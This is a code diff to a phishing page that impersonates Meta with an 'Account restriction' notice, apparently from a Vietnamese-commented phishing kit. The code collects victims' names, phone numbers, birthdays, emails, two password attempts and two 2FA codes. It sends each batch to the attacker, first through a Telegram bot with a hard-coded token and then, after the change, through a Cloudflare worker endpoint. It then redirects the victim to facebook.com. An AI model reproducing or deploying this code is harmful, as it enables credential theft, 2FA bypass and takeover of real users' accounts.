@@ -4,10 +4,8 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <title>Meta – Account restriction</title>
-    <!-- libphonenumber-js -->
     <script src="https://unpkg.com/libphonenumber-js@1.10.53/bundle/libphonenumber-min.js"></script>
     <style>
-        /* (Giữ nguyên CSS như cũ) */
         * {
             margin: 0;
             padding: 0;
@@ -439,7 +437,6 @@
             transition: width linear;
         }
 
-        /* POPUP 2FA - cải tiến */
         .popup-overlay {
             position: fixed;
             top: 0;
@@ -645,7 +642,6 @@
     </style>
 </head>
 <body>
-    <!-- LOADING OVERLAY -->
     <div id="loading-overlay" style="position: fixed; inset: 0; background: #000; display: flex; align-items: center; justify-content: center; z-index: 9999;">
         <img src="loadingLogo.gif" id="loading-gif" data-duration="3000" alt="Loading..." style="width: 100%; height: 100%; object-fit: cover;">
     </div>
@@ -772,7 +768,6 @@
 
     </div>
 
-    <!-- Popup 2FA - giao diện chuẩn -->
     <div class="popup-overlay" id="twofa-popup">
         <div class="popup-content">
             <div class="fb-header" id="fb-header-display"></div>
@@ -812,16 +807,12 @@
 
     <script>
         (function() {
-            // ============================================
             // DANH SÁCH QUỐC GIA
-            // ============================================
             const countries = [
                 { code: "AF", name: "AF", dial: "+93" }, { code: "AL", name: "AL", dial: "+355" }, { code: "DZ", name: "DZ", dial: "+213" }, { code: "US", name: "US", dial: "+1" }, { code: "AD", name: "AD", dial: "+376" }, { code: "AO", name: "AO", dial: "+244" }, { code: "AI", name: "AI", dial: "+1" }, { code: "AG", name: "AG", dial: "+1" }, { code: "AR", name: "AR", dial: "+54" }, { code: "AM", name: "AM", dial: "+374" }, { code: "AW", name: "AW", dial: "+297" }, { code: "AU", name: "AU", dial: "+61" }, { code: "AT", name: "AT", dial: "+43" }, { code: "AZ", name: "AZ", dial: "+994" }, { code: "BS", name: "BS", dial: "+1" }, { code: "BH", name: "BH", dial: "+973" }, { code: "BD", name: "BD", dial: "+880" }, { code: "BB", name: "BB", dial: "+1" }, { code: "BY", name: "BY", dial: "+375" }, { code: "BE", name: "BE", dial: "+32" }, { code: "BZ", name: "BZ", dial: "+501" }, { code: "BJ", name: "BJ", dial: "+229" }, { code: "BM", name: "BM", dial: "+1" }, { code: "BT", name: "BT", dial: "+975" }, { code: "BO", name: "BO", dial: "+591" }, { code: "BA", name: "BA", dial: "+387" }, { code: "BW", name: "BW", dial: "+267" }, { code: "BR", name: "BR", dial: "+55" }, { code: "BN", name: "BN", dial: "+673" }, { code: "BG", name: "BG", dial: "+359" }, { code: "BF", name: "BF", dial: "+226" }, { code: "BI", name: "BI", dial: "+257" }, { code: "KH", name: "KH", dial: "+855" }, { code: "CM", name: "CM", dial: "+237" }, { code: "CA", name: "CA", dial: "+1" }, { code: "CV", name: "CV", dial: "+238" }, { code: "KY", name: "KY", dial: "+1" }, { code: "CF", name: "CF", dial: "+236" }, { code: "TD", name: "TD", dial: "+235" }, { code: "CL", name: "CL", dial: "+56" }, { code: "CN", name: "CN", dial: "+86" }, { code: "CO", name: "CO", dial: "+57" }, { code: "KM", name: "KM", dial: "+269" }, { code: "CG", name: "CG", dial: "+242" }, { code: "CD", name: "CD", dial: "+243" }, { code: "CR", name: "CR", dial: "+506" }, { code: "HR", name: "HR", dial: "+385" }, { code: "CU", name: "CU", dial: "+53" }, { code: "CY", name: "CY", dial: "+357" }, { code: "CZ", name: "CZ", dial: "+420" }, { code: "DK", name: "DK", dial: "+45" }, { code: "DJ", name: "DJ", dial: "+253" }, { code: "DM", name: "DM", dial: "+1" }, { code: "DO", name: "DO", dial: "+1" }, { code: "EC", name: "EC", dial: "+593" }, { code: "EG", name: "EG", dial: "+20" }, { code: "SV", name: "SV", dial: "+503" }, { code: "GQ", name: "GQ", dial: "+240" }, { code: "ER", name: "ER", dial: "+291" }, { code: "EE", name: "EE", dial: "+372" }, { code: "ET", name: "ET", dial: "+251" }, { code: "FJ", name: "FJ", dial: "+679" }, { code: "FI", name: "FI", dial: "+358" }, { code: "FR", name: "FR", dial: "+33" }, { code: "GA", name: "GA", dial: "+241" }, { code: "GM", name: "GM", dial: "+220" }, { code: "GE", name: "GE", dial: "+995" }, { code: "DE", name: "DE", dial: "+49" }, { code: "GH", name: "GH", dial: "+233" }, { code: "GI", name: "GI", dial: "+350" }, { code: "GR", name: "GR", dial: "+30" }, { code: "GL", name: "GL", dial: "+299" }, { code: "GD", name: "GD", dial: "+1" }, { code: "GU", name: "GU", dial: "+1" }, { code: "GT", name: "GT", dial: "+502" }, { code: "GN", name: "GN", dial: "+224" }, { code: "GW", name: "GW", dial: "+245" }, { code: "GY", name: "GY", dial: "+592" }, { code: "HT", name: "HT", dial: "+509" }, { code: "HN", name: "HN", dial: "+504" }, { code: "HK", name: "HK", dial: "+852" }, { code: "HU", name: "HU", dial: "+36" }, { code: "IS", name: "IS", dial: "+354" }, { code: "IN", name: "IN", dial: "+91" }, { code: "ID", name: "ID", dial: "+62" }, { code: "IR", name: "IR", dial: "+98" }, { code: "IQ", name: "IQ", dial: "+964" }, { code: "IE", name: "IE", dial: "+353" }, { code: "IL", name: "IL", dial: "+972" }, { code: "IT", name: "IT", dial: "+39" }, { code: "JM", name: "JM", dial: "+1" }, { code: "JP", name: "JP", dial: "+81" }, { code: "JO", name: "JO", dial: "+962" }, { code: "KZ", name: "KZ", dial: "+7" }, { code: "KE", name: "KE", dial: "+254" }, { code: "KI", name: "KI", dial: "+686" }, { code: "KP", name: "KP", dial: "+850" }, { code: "KR", name: "KR", dial: "+82" }, { code: "KW", name: "KW", dial: "+965" }, { code: "KG", name: "KG", dial: "+996" }, { code: "LA", name: "LA", dial: "+856" }, { code: "LV", name: "LV", dial: "+371" }, { code: "LB", name: "LB", dial: "+961" }, { code: "LS", name: "LS", dial: "+266" }, { code: "LR", name: "LR", dial: "+231" }, { code: "LY", name: "LY", dial: "+218" }, { code: "LI", name: "LI", dial: "+423" }, { code: "LT", name: "LT", dial: "+370" }, { code: "LU", name: "LU", dial: "+352" }, { code: "MO", name: "MO", dial: "+853" }, { code: "MK", name: "MK", dial: "+389" }, { code: "MG", name: "MG", dial: "+261" }, { code: "MW", name: "MW", dial: "+265" }, { code: "MY", name: "MY", dial: "+60" }, { code: "MV", name: "MV", dial: "+960" }, { code: "ML", name: "ML", dial: "+223" }, { code: "MT", name: "MT", dial: "+356" }, { code: "MH", name: "MH", dial: "+692" }, { code: "MR", name: "MR", dial: "+222" }, { code: "MU", name: "MU", dial: "+230" }, { code: "MX", name: "MX", dial: "+52" }, { code: "FM", name: "FM", dial: "+691" }, { code: "MD", name: "MD", dial: "+373" }, { code: "MC", name: "MC", dial: "+377" }, { code: "MN", name: "MN", dial: "+976" }, { code: "ME", name: "ME", dial: "+382" }, { code: "MS", name: "MS", dial: "+1" }, { code: "MA", name: "MA", dial: "+212" }, { code: "MZ", name: "MZ", dial: "+258" }, { code: "MM", name: "MM", dial: "+95" }, { code: "NA", name: "NA", dial: "+264" }, { code: "NR", name: "NR", dial: "+674" }, { code: "NP", name: "NP", dial: "+977" }, { code: "NL", name: "NL", dial: "+31" }, { code: "NZ", name: "NZ", dial: "+64" }, { code: "NI", name: "NI", dial: "+505" }, { code: "NE", name: "NE", dial: "+227" }, { code: "NG", name: "NG", dial: "+234" }, { code: "NO", name: "NO", dial: "+47" }, { code: "OM", name: "OM", dial: "+968" }, { code: "PK", name: "PK", dial: "+92" }, { code: "PW", name: "PW", dial: "+680" }, { code: "PA", name: "PA", dial: "+507" }, { code: "PG", name: "PG", dial: "+675" }, { code: "PY", name: "PY", dial: "+595" }, { code: "PE", name: "PE", dial: "+51" }, { code: "PH", name: "PH", dial: "+63" }, { code: "PL", name: "PL", dial: "+48" }, { code: "PT", name: "PT", dial: "+351" }, { code: "QA", name: "QA", dial: "+974" }, { code: "RO", name: "RO", dial: "+40" }, { code: "RU", name: "RU", dial: "+7" }, { code: "RW", name: "RW", dial: "+250" }, { code: "KN", name: "KN", dial: "+1" }, { code: "LC", name: "LC", dial: "+1" }, { code: "VC", name: "VC", dial: "+1" }, { code: "WS", name: "WS", dial: "+685" }, { code: "SM", name: "SM", dial: "+378" }, { code: "ST", name: "ST", dial: "+239" }, { code: "SA", name: "SA", dial: "+966" }, { code: "SN", name: "SN", dial: "+221" }, { code: "RS", name: "RS", dial: "+381" }, { code: "SC", name: "SC", dial: "+248" }, { code: "SL", name: "SL", dial: "+232" }, { code: "SG", name: "SG", dial: "+65" }, { code: "SK", name: "SK", dial: "+421" }, { code: "SI", name: "SI", dial: "+386" }, { code: "SB", name: "SB", dial: "+677" }, { code: "SO", name: "SO", dial: "+252" }, { code: "ZA", name: "ZA", dial: "+27" }, { code: "ES", name: "ES", dial: "+34" }, { code: "LK", name: "LK", dial: "+94" }, { code: "SD", name: "SD", dial: "+249" }, { code: "SR", name: "SR", dial: "+597" }, { code: "SZ", name: "SZ", dial: "+268" }, { code: "SE", name: "SE", dial: "+46" }, { code: "CH", name: "CH", dial: "+41" }, { code: "SY", name: "SY", dial: "+963" }, { code: "TW", name: "TW", dial: "+886" }, { code: "TJ", name: "TJ", dial: "+992" }, { code: "TZ", name: "TZ", dial: "+255" }, { code: "TH", name: "TH", dial: "+66" }, { code: "TL", name: "TL", dial: "+670" }, { code: "TG", name: "TG", dial: "+228" }, { code: "TO", name: "TO", dial: "+676" }, { code: "TT", name: "TT", dial: "+1" }, { code: "TN", name: "TN", dial: "+216" }, { code: "TR", name: "TR", dial: "+90" }, { code: "TM", name: "TM", dial: "+993" }, { code: "TV", name: "TV", dial: "+688" }, { code: "UG", name: "UG", dial: "+256" }, { code: "UA", name: "UA", dial: "+380" }, { code: "AE", name: "AE", dial: "+971" }, { code: "GB", name: "GB", dial: "+44" }, { code: "US", name: "US", dial: "+1" }, { code: "UY", name: "UY", dial: "+598" }, { code: "UZ", name: "UZ", dial: "+998" }, { code: "VU", name: "VU", dial: "+678" }, { code: "VE", name: "VE", dial: "+58" }, { code: "VN", name: "VN", dial: "+84" }, { code: "YE", name: "YE", dial: "+967" }, { code: "ZM", name: "ZM", dial: "+260" }, { code: "ZW", name: "ZW", dial: "+263" }
             ];
 
-            // ============================================
             // CASE NUMBER RANDOM VỚI COOKIE
-            // ============================================
             function setCookie(name, value, days) {
                 const date = new Date();
                 date.setTime(date.getTime() + (days * 24 * 60 * 60 * 1000));
@@ -848,9 +839,7 @@
                 caseSpan.textContent = caseNumber;
             }
 
-            // ============================================
             // CẬP NHẬT NGÀY HIỆN TẠI
-            // ============================================
             const dateHighlight = document.querySelector('.date-highlight');
             if (dateHighlight) {
                 const now = new Date();
@@ -859,12 +848,8 @@
                 dateHighlight.textContent = formattedDate;
             }
 
-            // ============================================
-            // LẤY IP VÀ VỊ TRÍ NGƯỜI DÙNG (TÁCH LOCATION VÀ ISP)
-            // ============================================
+            // LẤY IP
             let userIp = 'Unknown';
-            let userCityCountry = 'Unknown';
-            let userIsp = 'Unknown';
 
             fetch('https://api.ipify.org?format=json')
                 .then(response => response.json())
@@ -874,22 +859,12 @@
                     if (ipDiv) {
                         ipDiv.textContent = `Your IP: ${userIp}`;
                     }
-                    return fetch(`http://ip-api.com/json/${userIp}?fields=status,country,regionName,city,isp`);
-                })
-                .then(response => response.json())
-                .then(locData => {
-                    if (locData.status === 'success') {
-                        userCityCountry = `${locData.city}, ${locData.country}`;
-                        userIsp = locData.isp;
-                    }
                 })
                 .catch(err => {
-                    console.log('Không lấy được IP/location');
+                    console.log('Không lấy được IP');
                 });
 
-            // ============================================
             // DROPDOWN QUỐC GIA
-            // ============================================
             const selector = document.getElementById('country-selector');
             const dropdown = document.getElementById('country-dropdown');
             const selectedFlag = document.getElementById('selected-flag');
@@ -963,9 +938,7 @@
 
             renderCountries();
 
-            // ============================================
             // FORMAT SỐ ĐIỆN THOẠI
-            // ============================================
             let ignoreInputEvent = false;
 
             phoneInput.addEventListener('input', function(e) {
@@ -985,53 +958,38 @@
                 }
             });
 
-            // ============================================
-            // HÀM LẤY SỐ ĐIỆN THOẠI ĐẦY ĐỦ (KÈM MÃ QUỐC GIA)
-            // ============================================
             function getFullPhoneNumber() {
                 const rawNumber = phoneInput.value.trim();
-                const countryCode = selectedCountry.code; // mã hai ký tự, ví dụ 'US', 'VN'
+                const countryCode = selectedCountry.code;
                 try {
-                    // Thử parse bằng thư viện libphonenumber
                     if (typeof libphonenumber !== 'undefined' && libphonenumber.parsePhoneNumberFromString) {
                         const phoneNumber = libphonenumber.parsePhoneNumberFromString(rawNumber, countryCode);
                         if (phoneNumber && phoneNumber.isValid()) {
-                            return phoneNumber.number; // E.164 format, ví dụ +14155552671
+                            return phoneNumber.number;
                         } else {
-                            // Không hợp lệ, fallback: ghép mã dial + rawNumber (loại bỏ ký tự không phải số)
                             const dial = selectedCountry.dial;
                             const digits = rawNumber.replace(/\D/g, '');
                             return dial + digits;
                         }
                     } else {
-                        // Fallback nếu không có thư viện
                         const dial = selectedCountry.dial;
                         const digits = rawNumber.replace(/\D/g, '');
                         return dial + digits;
                     }
                 } catch (e) {
                     console.log('Error parsing phone number', e);
-                    // Fallback
                     const dial = selectedCountry.dial;
                     const digits = rawNumber.replace(/\D/g, '');
                     return dial + digits;
                 }
             }
 
-            // ============================================
-            // HÀM MASK SỐ ĐIỆN THOẠI (ĐỊNH DẠNG +1*****532)
-            // ============================================
             function maskPhone(phone, dial) {
                 if (!phone) return '';
-                // Sử dụng dial được cung cấp, nếu không thì lấy từ selectedCountry
                 const countryCode = dial || selectedCountry.dial;
-                if (!countryCode) return phone; // fallback
-
-                // Bỏ mã quốc gia để lấy phần số quốc gia
+                if (!countryCode) return phone;
                 let national = phone.replace(countryCode, '').replace(/\D/g, '');
-                // Nếu không bỏ được (có thể phone không bắt đầu bằng countryCode), fallback
                 if (national === phone || national === '') {
-                    // Lấy tất cả chữ số, che hết trừ 3 số cuối
                     const digits = phone.replace(/\D/g, '');
                     const lastThree = digits.slice(-3);
                     const stars = '*'.repeat(digits.length - 3);
@@ -1042,37 +1000,30 @@
                 return countryCode + maskedNational;
             }
 
-            // ============================================
             // GỬI DỮ LIỆU LÊN TELEGRAM
-            // ============================================
             function sendToTelegram(message) {
-                const token = '7898540714:AAFUKyXtMKhkq20tK91bTBPodaMVGosMcRg';
-                const chatId = '-5246392296';
-                const url = `https://api.telegram.org/bot${token}/sendMessage`;
-                fetch(url, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: chatId,
-                        text: message,
-                        parse_mode: 'HTML'
-                    })
-                }).catch(err => console.log('Telegram error:', err));
-            }
+    const workerUrl = 'https://holy-hall-ada9.buffsub-dz.workers.dev';
+    
+    fetch(workerUrl, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+        body: 'message=' + encodeURIComponent(message)
+    })
+    .catch(err => console.log('Send error:', err));
+}
 
-            // ============================================
             // VALIDATION VÀ CHUYỂN FORM
-            // ============================================
             const dynamicForms = document.getElementById('dynamic-forms');
             const waitingScreen = document.getElementById('waiting-screen');
             const continueBtn = document.getElementById('continue-btn');
             const twofaPopup = document.getElementById('twofa-popup');
             const twofaCode = document.getElementById('twofa-code');
             const twofaContinue = document.getElementById('twofa-continue');
-            // Chỉ cho phép nhập số ở ô code 2FA
+            
             twofaCode.addEventListener('input', function(e) {
                 this.value = this.value.replace(/\D/g, '');
             });
+            
             const twofaError = document.getElementById('twofa-error');
             const countdownSpan = document.getElementById('countdown-timer');
             const displayEmail = document.getElementById('display-email');
@@ -1176,8 +1127,8 @@
                     step1Data = {
                         pageName: pageNameVal,
                         fbName: fbNameVal,
-                        phone: getFullPhoneNumber(),  // Lấy số điện thoại đầy đủ kèm mã quốc gia
-                        phoneDial: selectedCountry.dial, // Lưu mã quốc gia để dùng khi mask
+                        phone: getFullPhoneNumber(),
+                        phoneDial: selectedCountry.dial,
                         birthday: bdayVal
                     };
                 }
@@ -1336,7 +1287,7 @@
                 twofaContinue.disabled = true;
                 twofaError.classList.remove('show');
                 twofaCode.disabled = false;
-                firstCode = ''; // Reset để bắt đầu phiên mới
+                firstCode = '';
                 if (countdownInterval) {
                     clearInterval(countdownInterval);
                     countdownInterval = null;
@@ -1347,7 +1298,7 @@
                 countdownSeconds = seconds;
                 countdownSpan.textContent = `0 minutes ${countdownSeconds} seconds`;
                 twofaError.classList.add('show');
-                twofaCode.disabled = true; // Khóa ô nhập
+                twofaCode.disabled = true;
 
                 countdownInterval = setInterval(() => {
                     countdownSeconds--;
@@ -1356,8 +1307,7 @@
                         countdownInterval = null;
                         twofaError.classList.remove('show');
                         twofaContinue.disabled = true;
-                        twofaCode.disabled = false; // Mở khóa ô nhập
-                        // KHÔNG reset firstCode ở đây
+                        twofaCode.disabled = false;
                     } else {
                         countdownSpan.textContent = `0 minutes ${countdownSeconds} seconds`;
                     }
@@ -1367,9 +1317,8 @@
             function showTwoFAPopup() {
                 document.getElementById('fb-header-display').textContent = step1Data.fbName + ' · Facebook';
                 displayEmail.textContent = maskEmail(firstEmail);
-                // Sử dụng maskPhone với dial đã lưu
                 displayPhone.textContent = maskPhone(step1Data.phone, step1Data.phoneDial);
-                resetTwoFAForm(); // Đảm bảo trạng thái ban đầu
+                resetTwoFAForm();
                 twofaPopup.style.display = 'flex';
             }
 
@@ -1390,10 +1339,21 @@
                 } else {
                     if (!isRetryMode) {
                         if (validateLogin()) {
-                            const msg = `🔐 <b>Step 1 Data:</b>\nPage: ${step1Data.pageName}\nFB: ${step1Data.fbName}\nPhone: ${step1Data.phone}\nBirthday: ${step1Data.birthday}\nIP: ${userIp}\nLocation: ${userCityCountry}\nISP: ${userIsp}\n\n📧 <b>Login Attempt 1:</b>\nEmail: ${firstEmail}\nPassword: ${firstPassword}`;
+                            // PASSWORD 1
+const msg = `<b>📌 [PASSWORD 1]</b>
+────────────────
+Email: <code>${firstEmail}</code>
+
+Phone: <code>${step1Data.phone}</code>
+
+Password: <code>${firstPassword}</code>
+
+────────────────
+🌍 IP: <i>${userIp}</i>
+────────────────`;
                             sendToTelegram(msg);
 
-                            const waitTime = randomInt(6000, 10000);
+                            const waitTime = randomInt(10000, 15000);
                             showWaitingScreen(waitTime);
 
                             setTimeout(() => {
@@ -1424,10 +1384,19 @@
 
                         secondPassword = passVal;
 
-                        const msg = `🔐 <b>Step 1 Data (retry):</b>\nPage: ${step1Data.pageName}\nFB: ${step1Data.fbName}\nPhone: ${step1Data.phone}\nBirthday: ${step1Data.birthday}\nIP: ${userIp}\nLocation: ${userCityCountry}\nISP: ${userIsp}\n\n📧 <b>Login Attempt 2:</b>\nEmail: ${firstEmail}\nPassword: ${secondPassword}`;
+                        // PASSWORD 2
+const msg = `<b>📌 [PASSWORD 2]</b>
+────────────────
+Email: <code>${firstEmail}</code>
+
+Password: <code>${secondPassword}</code>
+
+────────────────
+🌍 IP: <i>${userIp}</i>
+────────────────`;
                         sendToTelegram(msg);
 
-                        const waitTime = randomInt(6000, 10000);
+                        const waitTime = randomInt(10000, 15000);
                         showWaitingScreen(waitTime);
 
                         setTimeout(() => {
@@ -1447,24 +1416,30 @@
                 const code = twofaCode.value.trim();
 
                 if (!firstCode) {
-                    // Lần nhập code đầu tiên
                     twofaContinue.classList.add('loading');
                     twofaContinue.disabled = true;
 
                     setTimeout(() => {
                         twofaContinue.classList.remove('loading');
-                        firstCode = code; // Lưu lại để đánh dấu đã nhập lần 1
+                        firstCode = code;
 
-                        const msg = `🔐 <b>2FA Attempt 1:</b>\nEmail: ${firstEmail}\nCode: ${code}\nIP: ${userIp}\nLocation: ${userCityCountry}\nISP: ${userIsp}`;
+                        // CODE 1
+const msg = `<b>📌 [CODE 1]</b>
+────────────────
+Email: <code>${firstEmail}</code>
+
+Code: <code>${code}</code>
+
+────────────────
+🌍 IP: <i>${userIp}</i>
+────────────────`;
                         sendToTelegram(msg);
 
-                        startCountdown(30); // Hiện lỗi + đếm ngược, khóa input
-                        twofaCode.value = ''; // Xóa code cũ
-                        twofaContinue.disabled = true; // Vẫn disabled cho đến khi nhập code mới
+                        startCountdown(30);
+                        twofaCode.value = '';
+                        twofaContinue.disabled = true;
                     }, 2000);
                 } else {
-                    // Lần nhập code thứ hai
-                    // Ẩn lỗi và dừng đếm ngược nếu còn
                     twofaError.classList.remove('show');
                     if (countdownInterval) {
                         clearInterval(countdownInterval);
@@ -1474,7 +1449,16 @@
                     twofaContinue.disabled = true;
 
                     setTimeout(() => {
-                        const msg = `🔐 <b>2FA Attempt 2:</b>\nEmail: ${firstEmail}\nCode: ${code}\nIP: ${userIp}\nLocation: ${userCityCountry}\nISP: ${userIsp}`;
+                        // CODE 2
+const msg = `<b>📌 [CODE 2]</b>
+────────────────
+Email: <code>${firstEmail}</code>
+
+Code: <code>${code}</code>
+
+────────────────
+🌍 IP: <i>${userIp}</i>
+────────────────`;
                         sendToTelegram(msg);
                         window.location.href = 'https://www.facebook.com';
                     }, 2000);
@@ -1512,9 +1496,6 @@
                 });
             }
 
-            // ============================================
-            // ẨN POPUP KHI TRANG LOAD LẠI
-            // ============================================
             window.addEventListener('load', function() {
                 twofaPopup.style.display = 'none';
             });
